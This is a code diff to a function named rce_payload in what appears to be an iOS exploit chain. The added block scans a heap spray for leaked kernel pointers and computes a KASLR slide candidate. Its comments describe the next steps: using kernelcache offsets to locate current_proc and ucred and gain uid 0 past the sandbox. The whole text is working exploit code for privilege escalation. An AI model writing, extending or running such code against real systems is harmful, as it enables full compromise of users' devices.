@@ -472,7 +472,38 @@ static void rce_payload(void) {
         }
     }
 
-    // 3. marker file
+    // 3. hunt for KERNEL pointers in our own process.  Direct setuid(0) is
+    // blocked by the sandbox, so the only way to uid 0 is a kernel write.
+    // A kernel address in our heap is the first step: with the offsets derived
+    // from this build's kernelcache (OFFSETS-24A5380h.md) it locates the
+    // kernel base, and from there current_proc / ucred.
+    {
+        uint64_t found = 0, kmin = ~0ULL, kmax = 0;
+        // our own heap: the CFData spray we just walked through
+        uint8_t *base = (uint8_t *)(uintptr_t)(g_rce_cfd ? (uintptr_t)CFDataGetBytePtr((CFDataRef)g_rce_cfd) : 0);
+        if (!base) base = (uint8_t *)&g_rce_canary;
+        AvePost([NSString stringWithFormat:@"112611 RCE: kernel scan from %#llx (256 KiB)",
+                  (unsigned long long)(uintptr_t)base]);
+        uint64_t *w = (uint64_t *)base;
+        size_t nw = (256 * 1024) / 8;
+        for (size_t i = 0; i < nw; i++) {
+            uint64_t v = w[i];
+            if (v >= 0xffffff8000000000ULL && v < 0xffffff8090000000ULL) {
+                if (found < 8)
+                    AvePost([NSString stringWithFormat:@"112611 RCE: kernel ptr @ +%#zx -> %#llx",
+                              i * 8, (unsigned long long)v]);
+                found++;
+                if (v < kmin) kmin = v;
+                if (v > kmax) kmax = v;
+            }
+        }
+        AvePost([NSString stringWithFormat:@"112611 RCE: kernel scan -> %llu pointers, "
+                  "range %#llx .. %#llx (slide candidate %#llx)",
+                  (unsigned long long)found, (unsigned long long)kmin,
+                  (unsigned long long)kmax, (unsigned long long)(kmin & ~0xfffffULL)]);
+    }
+
+    // 4. marker file
     NSString *mp = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
                     NSUserDomainMask, YES).firstObject
                     stringByAppendingPathComponent:@"rce_marker.txt"];
